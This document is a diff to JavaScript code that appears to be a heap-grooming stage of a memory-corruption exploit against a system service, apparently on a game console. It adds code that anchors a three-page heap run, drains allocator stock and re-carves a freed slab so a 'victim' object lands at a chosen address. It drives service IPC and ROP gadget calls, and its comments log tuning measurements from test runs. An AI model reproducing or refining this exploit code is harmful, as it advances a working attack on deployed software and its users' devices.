@@ -35,8 +35,8 @@
 
 import coreRuntime from "../src/core/runtime.mjs";
 import {nulWrites} from "../src/core/helpers/wave.mjs";
-import {classifyLanding, decideSweepAction, judgeAdjacency, planDrainComposition, settledLevel,
-    SETTLE_MAX_POLLS, SETTLE_POLL_MS, SYNCHRONIZER_PERMANENT_INDEX} from "./probe-solver-f.mjs";
+import {DRAIN_CHUNKS_PER_LONG, classifyLanding, decideSweepAction, judgeAdjacency, planDrainComposition,
+    settledLevel, SETTLE_MAX_POLLS, SETTLE_POLL_MS, SYNCHRONIZER_PERMANENT_INDEX} from "./probe-solver-f.mjs";
 /*
  * `log` comes from the live global lookup on purpose: the visuals patch reassigns
  * `globalThis.log` at run time, and a destructured import from the core API map would hold
@@ -221,8 +221,16 @@ const EARLY_PASS_RECOVER_BYTES = 0x60000;
  */
 const EARLY_WINDOW_FLOOR_BUDGET = 4;
 /* The prime's dose: the observed releases that shifted a front early ran 172-232 lights, so 180
- * sits inside that band. It costs 180 opens plus 180 closes (about 5 s) and returns every byte. */
-const EARLY_PRIME_PASS_ONE = true;
+ * sits inside that band. It costs 180 opens plus 180 closes (about 5 s) and returns every byte.
+ *
+ * Off since 2026-12-11. Its job was the front's INDEX, not the shot: the last three runs
+ * skipped it and the window still fronted (104, 36, 169) and the shot completed. When it does
+ * run, its ~90 three-page slabs are freed at its close -- after the run, before the release --
+ * so if the run anchor has not taken the run they are the bin-3 head and the front carves a
+ * prime slab (N != 1). The prime is a competitor first and an accelerator second; it comes
+ * back once the run anchor's carve and the front timing are measured separately.
+ */
+const EARLY_PRIME_PASS_ONE = false;
 const EARLY_PRIME_LIGHTS = 180;
 /* The partition probe: one light per population arena, after the run's outcome is decided. */
 const PARTITION_PROBE = true;
@@ -230,8 +238,57 @@ const PARTITION_PROBE_ARENAS = 8;
 const EARLY_FINE_MAX_LIGHTS = 400;
 /* The faucet can put a chunk on the freelist's head between the boundary and the anchor
  * (measured: the coin flip lost at ~40 chunks a second, log 162916) -- two extra holders
- * give the boundary's span three chances to survive its close. */
+ * give the boundary's span three chances to survive its close. They are the chunk-recycle
+ * mechanism's defence and are skipped when EARLY_RETURN_RECARVE is on: a dissolving slab
+ * does not want anything held in it. */
 const EARLY_ANCHOR_EXTRAS = 2;
+/*
+ * The run anchor (2026-12-11). The prime runs after P and frees ~90 three-page blocks; the
+ * window's front carves the head of the three-page bin, so it carves a prime slab above P
+ * instead of the run P left above itself. One class-13 group (cmd 1200, exactly one
+ * three-page slab) takes the run right after the fill, holds it through the prime, then
+ * closes: the run is the last three-page block freed before the window, so the front takes
+ * it. The class-42 top-up runs while the run is held, so the front's path scratch is served
+ * from a live chunk and does not split the run with a one-page carve.
+ */
+const EARLY_RUN_ANCHOR = true;
+const EARLY_RUN_ANCHOR_TOPUP = true;
+/*
+ * The return-recarve (2026-12-11), on since the first proven miss. The chunk recycle keeps
+ * the boundary's slab alive with anchors and lets the victim take the freed chunks by LIFO;
+ * the free order is not ours, so the data array can land on chunk 3 -- the 12:39 run proved
+ * the geometry (c=4, N=1) and still read original at 0x340, which is the k signature. The
+ * return-recarve lets the slab dissolve and reopens the victim in the same frame: the buddy
+ * hands the same three-page block back and the victim's four arrays take chunks 0..3 in
+ * allocation order, so the data array's chunk is the storage's own order and the aim stops
+ * depending on the recycle's LIFO.
+ *
+ * The stock drain (2026-12-12). The no-anchor form failed on the clean boot: the take read
+ * +0x3D80/+0x7F30 because the class-51 stock still had chunks from the window's earlier
+ * lights, so the victim's open never carved the boundary's returned page. The anchor now
+ * holds the boundary's slab's four free chunks and is closed with the boundary in the same
+ * frame, and one parity light fills the earlier lights' odd slab's four: the victim's open
+ * then finds the class empty and carves the boundary's page. The take's delta is positive by
+ * the anchor's four closed chunks (about +0x14D0), so the fresh gate is that band, not the
+ * no-anchor's -0x330. No dust cover: a faucet deposit in the slab would keep it alive and
+ * fall back to the chunk recycle.
+ *
+ * The run anchor still does not carve (the class-13 stock holds 118+ free chunks), but the
+ * prime is off, so nothing frees a three-page block after the run: it is the bin-3 head and
+ * the boundary's slab is the run. The recarve therefore still targets P+0x1000; the anchor
+ * becomes the guard again only when the prime or a game free can take that head.
+ */
+const EARLY_RETURN_RECARVE = true;
+/* The recarve's take band: the close of the boundary and the anchor (8 chunks) against the
+ * victim's open (4 arrays), about +0x14D0. The recycle's near-zero (+0x10/+0xC0) sits below
+ * the floor; a missed stock drain (+0x3D80 and above) sits above the ceiling. */
+const RECARVE_TAKE_FLOOR = 0x800;
+const RECARVE_TAKE_CEILING = 0x2500;
+/* The recarve probes: the anchor's open delta, the parity extra's delta, and the closes'
+ * own frame before the open, so the page's return and the stock's chunks are separated in
+ * the counter instead of guessed. Diagnostic only; the production take uses the atomic
+ * closeOpen frame. */
+const RECARVE_PROBE = true;
 
 /*
  * The manufactured gap and the extent pressure (PLACE-27), the fork's two steps in one. The gap
@@ -247,12 +304,15 @@ const EARLY_ANCHOR_EXTRAS = 2;
  * chain well under it: a refusal costs a run, crossing costs a console.
  */
 /*
- * Six pages, not ten. The pressure only has to beat what the front would prefer, and the front's
- * three-page request prefers anything from 3 to (gap - 2) pages, so a ten-page gap demands that
- * every extent up to nine pages be eaten -- a bar a hundred pages of population did not clear.
- * At six the bar is four, and the slack is one page: fence 1 + P 1 + the slab 3 = 5.
+ * Four pages, not six (2026-12-11). The run anchor needs the gap to be exact: four pages of
+ * burst plus its border objects make five pages, the fence takes one, P takes one, and the
+ * three pages above P are exactly one class-51 slab. At six the run is five pages; the
+ * front's three-page request is then only the best-fit if no exact three-page block exists,
+ * which the prime guarantees is false. The run anchor holds the three-page run across the
+ * prime, so the pressure no longer has to clear every short extent for the geometry: the
+ * run is the last three-page block freed before the window.
  */
-const GAP_PAGES = 6;
+const GAP_PAGES = 4;
 const GAP_EDGE = 33;
 const PRESSURE_PAGES = 8;
 /*
@@ -1049,6 +1109,42 @@ function spawnPathSlab(packet, source) {
 }
 
 /*
+ * A throwaway rename, to leave the class-42 bins with a free chunk. The run anchor needs the
+ * front's path scratch to be served from a live chunk: if the class-42 list is empty, the
+ * scratch asks the buddy for one page and splits the three-page run before the class-51 array
+ * can take it. The rename holds its object and its path copy (two class-42 chunks) for the
+ * handler, then frees them; a failed rename is the cheapest form because the chunks are still
+ * allocated and released. Run it while the run is held, never after the anchor's close.
+ */
+function topUpClass42(packet, label) {
+    const mount = getMountHandle("save");
+    const handle = mount ? cloneObject(mount.handle, mount.objId) : 0;
+
+    if (!handle) {
+        return "no-session";
+    }
+
+    const source = allocPage(PATH_BYTES + 0x100);
+    const destination = allocPage(PATH_BYTES + 0x100);
+
+    if (!source || !destination) {
+        closeHandle(handle);
+        return "no-buffer";
+    }
+
+    writeStr(source, normalizedPath(WAVE_DIR + "/topup", PATH_CHARS));
+    writeStr(destination, normalizedPath(WAVE_DIR + "/topupx", PATH_CHARS));
+    buildGuardPacket(packet, source, destination);
+
+    const transport = Number(sendIPC(handle, packet)) >>> 0;
+    const result = transport === 0 ? Number(cmifReply(packet).result) >>> 0 : transport;
+
+    closeHandle(handle);
+
+    return label + "=result:" + hex(result);
+}
+
+/*
  * What one target allocation did to the counter. A span still cached in its bin charges the
  * object's own chunks, about 0x1B30; a span carved from the page heap charges those chunks and
  * the pages with them. Only the second one is a block that starts where the frontier was, so
@@ -1713,7 +1809,7 @@ async function batchOpenLights(arena, count, scheduling) {
     return entries;
 }
 
-function saturateSpanClass(readerSession, packet, arena, label, floorBytes, maxLights) {
+function saturateSpanClass(readerSession, packet, arena, label, floorBytes, maxLights, withAnchor = true) {
     const entries = [];
     const counts = {cached: 0, between: 0, unknown: 0};
     let boundary = null;
@@ -1808,12 +1904,20 @@ function saturateSpanClass(readerSession, packet, arena, label, floorBytes, maxL
      */
     let anchor = null;
 
-    if (boundary) {
+    if (boundary && !withAnchor) {
+        note(label + ": no anchor, the boundary's slab is left to dissolve for the re-carve");
+    } else if (boundary) {
+        const anchorBefore = sampleFree(readerSession, packet);
         const opened = openDomainCommand(arena.session, arena.root, LIGHT_CMD, packet);
+        const anchorAfter = sampleFree(readerSession, packet);
 
         if (opened.ok) {
             anchor = {session: arena.session, object: opened.object};
-            note(label + ": the anchor is open, the boundary's slab survives its close");
+            note(label + ": the anchor is open" + (EARLY_RETURN_RECARVE
+                ? ", it holds the boundary's slab's free chunks for the frame"
+                : ", the boundary's slab survives its close") +
+                " delta=" + (anchorBefore.ok && anchorAfter.ok
+                ? signedHex(anchorAfter.free - anchorBefore.free) : "?"));
         } else {
             note("PIPELINE: " + label + " anchor failed result=" + hex(opened.result) +
                 " transport=" + hex(opened.transport));
@@ -1894,27 +1998,36 @@ function probeSpanInventory(label, readerSession, packet, arena, cap) {
  * deposit lands on the freed head. The close's transport is the frame's own step result; only
  * the open's reply needs a capture.
  */
-function victimHandoffSteps(working, closeTemplate, openTemplate, results, closeFirst) {
+function victimHandoffSteps(working, closeTemplates, openTemplate, results, closeFirst, withOpen = true) {
     const steps = [];
     const sends = [];
+    const closeSends = [];
 
     if (closeFirst) {
-        steps.push({fn: GADGET_MEMCPY,
-            args: [working, closeTemplate, BigInt(LIGHT_TEMPLATE_STRIDE), 0n]});
-        sends.push(steps.length);
-        steps.push(waveSend(working));
+        for (const closeTemplate of closeTemplates) {
+            steps.push({fn: GADGET_MEMCPY,
+                args: [working, closeTemplate, BigInt(LIGHT_TEMPLATE_STRIDE), 0n]});
+            sends.push(steps.length);
+            closeSends.push(steps.length);
+            steps.push(waveSend(working));
+        }
     }
 
-    steps.push({fn: GADGET_MEMCPY,
-        args: [working, openTemplate, BigInt(LIGHT_TEMPLATE_STRIDE), 0n]});
-    sends.push(steps.length);
-    steps.push(waveSend(working));
-    steps.push({fn: GADGET_MEMCPY,
-        args: [results, working + BigInt(DOMAIN_OBJECT), 8n, 0n]});
-    steps.push({fn: GADGET_MEMCPY,
-        args: [results + 8n, working + BigInt(DOMAIN_RESULT), 8n, 0n]});
+    let openSend = 0;
 
-    return {steps, sends};
+    if (withOpen) {
+        steps.push({fn: GADGET_MEMCPY,
+            args: [working, openTemplate, BigInt(LIGHT_TEMPLATE_STRIDE), 0n]});
+        sends.push(steps.length);
+        openSend = steps.length;
+        steps.push(waveSend(working));
+        steps.push({fn: GADGET_MEMCPY,
+            args: [results, working + BigInt(DOMAIN_OBJECT), 8n, 0n]});
+        steps.push({fn: GADGET_MEMCPY,
+            args: [results + 8n, working + BigInt(DOMAIN_RESULT), 8n, 0n]});
+    }
+
+    return {steps, sends, closeSends, openSend};
 }
 
 /*
@@ -1930,29 +2043,47 @@ function handoffBuffersReady(scheduling, buffers) {
  * they exist to shorten. Returns null when the scheduling walk fails or a page does not
  * allocate, and nameVictim then falls back to the JS close+open.
  */
-function makeVictimHandoffWorkers(arena, boundaryObjectId, command) {
+function makeVictimHandoffWorkers(arena, boundaryObjectId, anchorObjectId, command) {
     const scheduling = borrowThreadScheduling();
     const closeTemplate = allocPage(LIGHT_TEMPLATE_STRIDE);
+    const anchorTemplate = anchorObjectId ? allocPage(LIGHT_TEMPLATE_STRIDE) : 0;
     const openTemplate = allocPage(LIGHT_TEMPLATE_STRIDE);
     const working = allocPage(PACKET_BYTES);
     const results = allocPage(0x20);
     const waitBuf = allocPage(0x100);
     const buffers = [closeTemplate, openTemplate, working, results, waitBuf];
 
+    if (anchorTemplate) {
+        buffers.push(anchorTemplate);
+    }
+
     if (!handoffBuffersReady(scheduling, buffers)) {
         return null;
     }
 
     writeDomainRequestHeader(closeTemplate, boundaryObjectId);
+
+    const closeTemplates = [closeTemplate];
+
+    if (anchorTemplate) {
+        writeDomainRequestHeader(anchorTemplate, anchorObjectId);
+        closeTemplates.push(anchorTemplate);
+    }
+
     buildDomainOpenTemplate(openTemplate, arena.root, command);
     call_rop(GADGET_MEMSET, results, 0n, 0x20n);
 
-    const closeOpen = victimHandoffSteps(working, closeTemplate, openTemplate, results, true);
-    const openOnly = victimHandoffSteps(working, closeTemplate, openTemplate, results, false);
+    const closeOpen = victimHandoffSteps(working, closeTemplates, openTemplate, results, true);
+    const openOnly = victimHandoffSteps(working, closeTemplates, openTemplate, results, false);
+    const closeOnly = victimHandoffSteps(working, closeTemplates, openTemplate, results, true, false);
 
     return {
         closeOpen: makeWaveWorker(closeOpen.steps, closeOpen.sends, waveScheduling(scheduling, 0)),
         openOnly: makeWaveWorker(openOnly.steps, openOnly.sends, waveScheduling(scheduling, 0)),
+        closeOnly: makeWaveWorker(closeOnly.steps, closeOnly.sends, waveScheduling(scheduling, 0)),
+        closeSends: closeOpen.closeSends,
+        openSend: closeOpen.openSend,
+        openOnlySend: openOnly.openSend,
         results,
         waitBuf
     };
@@ -1969,8 +2100,7 @@ function makeVictimHandoffWorkers(arena, boundaryObjectId, command) {
  */
 function takeVictimInFrame(handoff, closeFirst, arena) {
     const worker = closeFirst ? handoff.closeOpen : handoff.openOnly;
-    const openIndex = closeFirst ? 3 : 1;
-    const closeIndex = 1;
+    const openIndex = closeFirst ? handoff.openSend : handoff.openOnlySend;
     const launched = launchWaveWorker(worker, arena.session);
     const joined = Number(waitRawThread(launched.handle, 2000000000n, handoff.waitBuf)) >>> 0;
 
@@ -1985,31 +2115,64 @@ function takeVictimInFrame(handoff, closeFirst, arena) {
     const transport = Number(readFrameResult(worker.frame, openIndex)) >>> 0;
 
     if (closeFirst) {
-        const closeTransport = Number(readFrameResult(worker.frame, closeIndex)) >>> 0;
+        for (const closeIndex of handoff.closeSends) {
+            const closeTransport = Number(readFrameResult(worker.frame, closeIndex)) >>> 0;
 
-        if (closeTransport !== 0) {
-            note("Taking the victim back: the boundary's close answered transport=" + hex(closeTransport));
+            if (closeTransport !== 0) {
+                note("Taking the victim back: a close answered transport=" + hex(closeTransport));
+            }
         }
     }
 
     return {ok: reply.ok, object: reply.object, result: reply.result, transport};
 }
 
-async function nameVictim(readerSession, packet, arena, boundaryLight) {
+function runVictimCloseFrame(handoff, arena) {
+    const launched = launchWaveWorker(handoff.closeOnly, arena.session);
+    const joined = Number(waitRawThread(launched.handle, 2000000000n, handoff.waitBuf)) >>> 0;
+
+    if (joined !== 0) {
+        note("Probing the recarve: the close frame did not join, rc=" + hex(joined));
+        return {ok: false, transports: []};
+    }
+
+    closeRawThread(launched.handle);
+
+    const transports = handoff.closeSends.map(index =>
+        Number(readFrameResult(handoff.closeOnly.frame, index)) >>> 0);
+
+    return {ok: transports.every(transport => transport === 0), transports};
+}
+
+async function nameVictim(readerSession, packet, arena, boundaryLight, anchorLight = null) {
     /*
      * The dust cover: the fill's transients land on the head only once, and this pause makes
      * them land BEFORE the boundary's free instead of between it and the victim. The close
      * then re-tops the LIFO, and the victim's K-array takes the boundary's chunk back.
+     *
+     * The return-recarve wants the opposite: the slab must still be empty at the close, so
+     * a faucet deposit would keep `used` above zero and fall back to the chunk recycle. No
+     * pause, and one take only: a second, open-only take would be a cached open whose
+     * negative delta proves nothing about the slab.
      */
-    await waitMs(VICTIM_HANDOFF_SETTLE_MS);
+    const settleMs = EARLY_RETURN_RECARVE ? 0 : VICTIM_HANDOFF_SETTLE_MS;
+
+    if (settleMs > 0) {
+        await waitMs(settleMs);
+    }
 
     /* Built before the close: the frames' pages and memsets must not land in the gap they exist
      * to shorten. A null handoff means the scheduling walk failed, and the JS close+open below
      * keeps the old behaviour. */
-    const handoff = makeVictimHandoffWorkers(arena, boundaryLight.object, HEAVY_CMD);
+    const handoff = makeVictimHandoffWorkers(arena, boundaryLight.object,
+                                             anchorLight ? anchorLight.object : 0, HEAVY_CMD);
 
     if (!handoff) {
         closeDomainObjectNow(boundaryLight.session, boundaryLight.object, packet);
+
+        if (anchorLight) {
+            closeDomainObjectNow(anchorLight.session, anchorLight.object, packet);
+        }
     }
 
     /* The take loop: each open reads the head's top, and the reading's band is the verdict.
@@ -2020,14 +2183,31 @@ async function nameVictim(readerSession, packet, arena, boundaryLight) {
      * every take carves, the loop gives up, and the pass-level retry re-derives the span. */
     let victim = null;
     let delta = null;
+    const takeAttempts = EARLY_RETURN_RECARVE ? 1 : VICTIM_TAKE_ATTEMPTS;
 
-    for (let take = 1; take <= VICTIM_TAKE_ATTEMPTS; take++) {
+    for (let take = 1; take <= takeAttempts; take++) {
         const before = sampleFree(readerSession, packet);
+        const probe = EARLY_RETURN_RECARVE && RECARVE_PROBE && handoff && take === 1;
         let opened;
+        let after = null;
 
         /* The close does not move the arena's free counter, so sampling before the frame reads
          * the same baseline the JS path took between the close and the open. */
-        if (handoff) {
+        if (probe) {
+            const closeFrame = runVictimCloseFrame(handoff, arena);
+            const afterCloses = sampleFree(readerSession, packet);
+
+            opened = takeVictimInFrame(handoff, false, arena);
+            after = sampleFree(readerSession, packet);
+
+            note("Probing the recarve: close=" + (before.ok && afterCloses.ok
+                ? signedHex(afterCloses.free - before.free) : "?") +
+                " open=" + (afterCloses.ok && after.ok
+                ? signedHex(after.free - afterCloses.free) : "?") +
+                " total=" + (before.ok && after.ok
+                ? signedHex(after.free - before.free) : "?") +
+                " closeTransports=" + closeFrame.transports.map(hex).join(","));
+        } else if (handoff) {
             opened = takeVictimInFrame(handoff, take === 1, arena);
         } else {
             opened = openDomainCommand(arena.session, arena.root, HEAVY_CMD, packet);
@@ -2039,14 +2219,23 @@ async function nameVictim(readerSession, packet, arena, boundaryLight) {
             return {ok: false, entry: null, delta: null};
         }
 
-        const after = sampleFree(readerSession, packet);
+        if (!after) {
+            after = sampleFree(readerSession, packet);
+        }
+
         const takeDelta = before.ok && after.ok ? after.free - before.free : null;
+        const recycled = takeDelta !== null && takeDelta > 0 && takeDelta < RECARVE_TAKE_FLOOR;
+        const recarved = takeDelta !== null &&
+            takeDelta > RECARVE_TAKE_FLOOR && takeDelta < RECARVE_TAKE_CEILING;
+        const accepted = EARLY_RETURN_RECARVE ? recarved : recycled;
 
         note("Taking the victim back: take " + take + " delta=" +
             (takeDelta === null ? "?" : signedHex(takeDelta)) +
-            " recycled=" + (takeDelta !== null && takeDelta > 0 && takeDelta < 0x2000 ? "yes" : "check"));
+            " mode=" + (EARLY_RETURN_RECARVE ? "recarve" : "recycle") +
+            " recycled=" + (recycled ? "yes" : "no") +
+            " recarved=" + (recarved ? "yes" : "no"));
 
-        if (takeDelta !== null && takeDelta > 0 && takeDelta < 0x2000) {
+        if (accepted) {
             victim = {session: arena.session, object: opened.object};
             delta = takeDelta;
             break;
@@ -3083,14 +3272,30 @@ const SWEEP_PARKING_RETRIES = 0;
  */
 const SWEEP_ATTEMPTS_PER_F = 1;
 /*
- * 2026-12-11: the protocol's diff (PROTOCOLE-RUN-DECISIF.md) is applied. WAVE-29 consequence 1
- * says a single f=0 attempt always fires cold -- sixteen copies, one at n=9 -- and T=f+4 needs
- * an attempt already preceded or a throwaway warm-up. Seven attempts up the f axis give both:
- * only the run's first attempt is cold, and the compositions grow to DRAIN_MAX_F=6. The early
- * chain hands over one victim and only the first attempt carves P, so this is a measurement of
- * the miss's decomposition, not a second chance at a hit.
+ * 2026-12-11, second cut: the f axis is off. The 12:25 run froze on the f=6 attempt (the log
+ * stops at its launch, no Cleanup complete), the same shape as the 15:56 death after fourteen
+ * attempts. Every step after the first reads unread:release by construction -- the first
+ * attempt already carved P and released the victim -- so the axis never proved anything it
+ * could use. The first attempt is the shot; a retry is a second pass, not another f.
+ * SWEEP_ATTEMPTS_PER_F stays 1 so the loop keeps its shape if the axis comes back.
  */
-const SWEEP_MAX_F = 6;
+const SWEEP_MAX_F = 0;
+/*
+ * The first attempt's class-42 pre-drain, off since 2026-12-11. It was armed to absorb the ~2
+ * free chunks the head slab still holds at f=0 (WAVE-30), so that the guards' four chunks carve
+ * the page instead of taking those two. The measurement retired it: the drainer is launched
+ * before the guards and they only leave once its launch byte is set, which pushes their arrival
+ * past the trigger's snapshot. Over the whole corpus, parking against the composition reads
+ *
+ *     drainer = 0   52 parked / 47 unparks      53 %
+ *     drainer = 1    2 parked / 20 unparks       9 %
+ *
+ * The drainer buys two chunks of dose and pays 44 points of parking. The dose it bought was
+ * never enough on its own anyway (52 proven runs, all `readback=original`), so the trade is a
+ * loss. Left coded rather than deleted: it is the one precedent for a role that must be
+ * launched *after* the guards if it ever comes back.
+ */
+const FIRST_ATTEMPT_DRAINER = false;
 /* Snapshots of the two completion bytes while the handlers come in. */
 /*
  * The trigger fires 200 us after the guard gate, on the worker's own sleep, so its request
@@ -3124,9 +3329,11 @@ const RUN_HEAD_RETURN_PROBE = true;
 const HEAD_PROBE_WINDOW_MS = 40;
 const COMMIT_CMD = 10;
 /*
- * One byte per 0x4000 block, 64 distinct blocks: eight dirtied at arm, which only pre-warm the
- * cache, and 56 inside the wave, which cmd 10 then flushes. The block count is what the hold
- * scales with; one dirty block measured 0.3 ms, the full set measured 14.6 ms (WAVE-21).
+ * One byte per 0x4000 block, 64 distinct blocks: eight dirtied at arm, 56 inside the wave.
+ * The arm's eight only pre-warm the block cache; the 64-at-arm variant (2026-12-12) read a
+ * 0.28 ms commit because the pipeline flushed those blocks before the first attempt. The
+ * wave's 56 dirty at wave time, so cmd 10 flushes the full set (~14.6 ms, WAVE-21). One
+ * dirty block = 0.3 ms.
  */
 const COMMIT_FILE_BYTES = 0x100000;
 const COMMIT_BLOCK_STRIDE = 0x4000;
@@ -4633,7 +4840,20 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
     for (let step = 0; step < (SWEEP_MAX_F + 1) * SWEEP_ATTEMPTS_PER_F; step++) {
         const fTry = Math.floor(step / SWEEP_ATTEMPTS_PER_F);
         const repeat = step % SWEEP_ATTEMPTS_PER_F;
-        const plan = planDrainComposition(fTry);
+        /*
+         * The first attempt's long drainer: it absorbs the class-42 head slab's two free
+         * chunks that the inert fill never took, so the guards' four chunks carve the page.
+         * The drainer is the f stock, not the page's dose: the plan carries its chunks and the
+         * dose ceiling widens by them, while the aim still assumes the guards' four.
+         */
+        const firstAttempt = step === 0;
+        let preDrain = 0;
+
+        if (firstAttempt && FIRST_ATTEMPT_DRAINER) {
+            preDrain = DRAIN_CHUNKS_PER_LONG;
+        }
+
+        const plan = planDrainComposition(fTry + preDrain);
 
         if (!plan.ok) {
             continue;
@@ -4645,7 +4865,8 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
          * wave's own megabyte and killed the service mid-sweep -- so the instrument has to
          * locate the death first, and only then pay for a reading where the state matters.
          */
-        note("Sweeping the grid: f=" + fTry + " repeat=" + repeat + " composing");
+        note("Sweeping the grid: f=" + fTry + " repeat=" + repeat +
+            (preDrain > 0 ? " predrain=" + preDrain : "") + " composing");
         const attemptDrainers = selectDrainers(prepared.drainers, plan);
         const expectedDrainers = plan.longDrainers + plan.shortDrainers;
 
@@ -5625,8 +5846,66 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step, wind
 
     await step("Filling page P", filledSample, "children=" + children.objects.length +
                " settled=" + describeSettledBytes(filled.bytes, fillExpected) +
-               " [" + describeSettle(filled.before) + " -> " + describeSettle(filled.after) + "]");
+               " [" + describeSettle(filled.before) + " -> " +
+               describeSettle(filled.after) + "]");
     last = filledSample;
+
+    /*
+     * The run anchor: two class-13 groups take the three-page run P leaves above itself, so
+     * the prime's ~90 returned three-page blocks cannot be the head the front carves. The
+     * first group absorbs the class-13 chunks the game already left free (measured 2026-12-11:
+     * 59, one slab's worth and no page); the second then has to carve, and the bin-3 head it
+     * takes is the run. The second group's 59 objects are one slab exactly (0x2FF0 of 0x3000)
+     * and stay open through the prime; closing it afterwards returns the run as the last
+     * three-page block before the window. The first group is closed right after the second
+     * opens: its chunks are the stock, not pages, so freeing them cannot move the three-page
+     * bin. The opens are skipped when the ceiling cannot take both: the run is then
+     * unprotected and the miss is a placement miss, not a silent one.
+     */
+    let runAnchor = null;
+
+    if (EARLY_RUN_ANCHOR) {
+        const beforeFirst = sampleFree(readerSession, packet);
+        const firstGroup = liveSessions + 2 > SESSION_CEILING
+            ? {ok: false, arenas: [], objects: [], detail: "the session ceiling is reached"}
+            : await openGroups(packet, 1);
+        const afterFirst = sampleFree(readerSession, packet);
+        let secondGroup = {ok: false, arenas: [], objects: [], detail: "the first group was not opened"};
+
+        if (firstGroup.ok) {
+            secondGroup = liveSessions + 1 > SESSION_CEILING
+                ? {ok: false, arenas: [], objects: [], detail: "the session ceiling is reached"}
+                : await openGroups(packet, 1);
+        }
+
+        const afterSecond = sampleFree(readerSession, packet);
+
+        if (firstGroup.ok && secondGroup.ok) {
+            closePopulation(firstGroup.arenas);
+            runAnchor = secondGroup;
+            note("Holding the run anchor: groups=2 objects=" +
+                (firstGroup.objects.length + secondGroup.objects.length) +
+                " first=" + (beforeFirst.ok && afterFirst.ok ?
+                signedHex(afterFirst.free - beforeFirst.free) : "?") +
+                " second=" + (afterFirst.ok && afterSecond.ok ?
+                signedHex(afterSecond.free - afterFirst.free) : "?") +
+                " total=" + (beforeFirst.ok && afterSecond.ok ?
+                signedHex(afterSecond.free - beforeFirst.free) : "?") +
+                " sessions=" + liveSessions);
+        } else {
+            if (firstGroup.ok) {
+                closePopulation(firstGroup.arenas);
+            }
+
+            if (secondGroup.ok) {
+                closePopulation(secondGroup.arenas);
+            }
+
+            note("PIPELINE: the run anchor was not opened (" +
+                (firstGroup.ok ? secondGroup.detail : firstGroup.detail) +
+                "), the prime can move the front");
+        }
+    }
 
     /*
      * The window passes, serial: they eat the hold's echo plus the faucet's refill,
@@ -5681,6 +5960,26 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step, wind
         }
     }
 
+    /*
+     * The run anchor's release: the top-up runs first, while the run is still held, so the
+     * front's path scratch finds a live class-42 chunk and its array demand is the one that
+     * materialises the deferred three-page return. Closing the second group then frees the
+     * run as the last three-page block before the window; the first group is already closed.
+     */
+    if (runAnchor) {
+        const topUp = EARLY_RUN_ANCHOR_TOPUP ? topUpClass42(packet, "topup") : "topup=off";
+        const closed = closeChildren(runAnchor.arenas[0].session, runAnchor.objects, packet);
+
+        closePopulation(runAnchor.arenas);
+
+        const released = sampleFree(readerSession, packet);
+
+        note("Releasing the run anchor: closed=" + closed + "/" + runAnchor.objects.length +
+            " " + topUp + " free=" + (released.ok ? hex(released.free) : "?") +
+            " -- the run is the last three-page block before the window");
+        runAnchor = null;
+    }
+
     let victim = null;
     let spentAttempts = 0;
     let readbackCandidates = [];
@@ -5724,7 +6023,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step, wind
         note("Hunting the boundary (pass " + pass + "): starting from free=" + (passStart.ok ? hex(passStart.free) : "?"));
 
         const mini = saturateSpanClass(readerSession, packet, windowArena, "Hunting the boundary (pass " + pass + ")",
-                                       MIX_FINE_FLOOR_BYTES, EARLY_FINE_MAX_LIGHTS);
+                                       MIX_FINE_FLOOR_BYTES, EARLY_FINE_MAX_LIGHTS, true);
 
         if (!mini.boundary && mini.entries.length === 0) {
             note("Hunting the boundary (pass " + pass + "): the floor declines every open (the returns are still in flight); no attempt spent");
@@ -5774,24 +6073,44 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step, wind
          */
         floorStopsInARow = 0;
 
-        const anchors = [mini.anchor];
+        /* The return-recarve's stock drain: the anchor holds the boundary's slab's four free
+         * chunks and closes with the boundary in the frame; the window's earlier lights pair
+         * up inside their slabs, so an odd count leaves four class-51 chunks free, and one
+         * extra light fills them. The victim's open then finds the class empty and carves the
+         * boundary's returned page. The recycle path keeps its multi-anchor defence. */
+        const anchors = mini.anchor ? [mini.anchor] : [];
+        let anchorExtras = 0;
 
-        for (let extra = 0; extra < EARLY_ANCHOR_EXTRAS; extra++) {
+        if (EARLY_RETURN_RECARVE) {
+            anchorExtras = mini.entries.length % 2;
+        } else {
+            anchorExtras = EARLY_ANCHOR_EXTRAS;
+        }
+
+        for (let extra = 0; extra < anchorExtras; extra++) {
+            const extraBefore = sampleFree(readerSession, packet);
             const opened = openDomainCommand(windowArena.session, windowArena.root, LIGHT_CMD, packet);
+            const extraAfter = sampleFree(readerSession, packet);
 
             if (opened.ok) {
                 anchors.push({session: windowArena.session, object: opened.object});
+                note("Draining the class-51 stock: entries=" + mini.entries.length +
+                    " front@" + mini.entries.length +
+                    " parity=" + anchorExtras + " extra=" + extra +
+                    " delta=" + (extraBefore.ok && extraAfter.ok
+                    ? signedHex(extraAfter.free - extraBefore.free) : "?"));
             }
         }
 
-        if (anchors.length < 2) {
+        if (!EARLY_RETURN_RECARVE && anchors.length < 2) {
             note("Hunting the boundary (pass " + pass + "): only " + anchors.length +
                 " holders, the span's survival rides the single anchor");
         }
 
-        const named = await nameVictim(readerSession, packet, windowArena, mini.boundary);
+        const named = await nameVictim(readerSession, packet, windowArena, mini.boundary,
+                                       anchors.length > 0 ? anchors[0] : null);
 
-        if (named.ok && named.delta !== null && named.delta > 0 && named.delta < 0x2000) {
+        if (named.ok && named.entry) {
             for (const light of mini.entries) {
                 mixLights.push(light);
             }
@@ -5801,7 +6120,9 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step, wind
             }
 
             victim = named.entry;
-            note("Hunting the boundary (pass " + pass + "): VICTIM RECYCLED, the boundary's chunk 0 at P+0x1000 is hers");
+            note("Hunting the boundary (pass " + pass + "): " +
+                (EARLY_RETURN_RECARVE ? "VICTIM RE-CARVED, the boundary's slab" :
+                    "VICTIM RECYCLED, the boundary's chunk 0") + " at P+0x1000 is hers");
 
             /*
              * The span fill, opened as the readback fan-out: the victim took chunk 0, these
@@ -5844,9 +6165,12 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step, wind
                 closeDomainObjectNow(arena.session, named.entry.object, packet);
             }
 
-            note("Hunting the boundary (pass " + pass + "): the recycle read delta=" +
+            note("Hunting the boundary (pass " + pass + "): the " +
+                (EARLY_RETURN_RECARVE ? "re-carve" : "recycle") + " read delta=" +
